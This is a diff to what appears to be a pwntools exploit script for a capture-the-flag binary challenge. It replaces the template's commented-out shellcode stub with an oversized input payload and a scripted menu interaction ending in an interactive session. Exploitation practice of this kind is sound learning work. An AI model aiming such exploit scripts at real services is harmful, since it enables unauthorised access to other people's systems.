@@ -41,16 +41,13 @@ continue
 # RWX:        Has RWX segments
 # Stripped:   No
 
+payload = b"\x01" + b"\x00" + b"nadjhf" +b"asdbjk"*200
+
 io = start()
 
-# shellcode = asm(shellcraft.sh())
-# payload = fit({
-#     32: 0xdeadbeef,
-#     'iaaa': [1, 2, 'Hello', 3]
-# }, length=128)
-# io.send(payload)
-# flag = io.recv(...)
-# log.success(flag)
+io.sendlineafter(b"> N (1-25): ",b"1337")
+
+io.sendlineafter(b"> Input: ", payload)
 
 io.interactive()
 
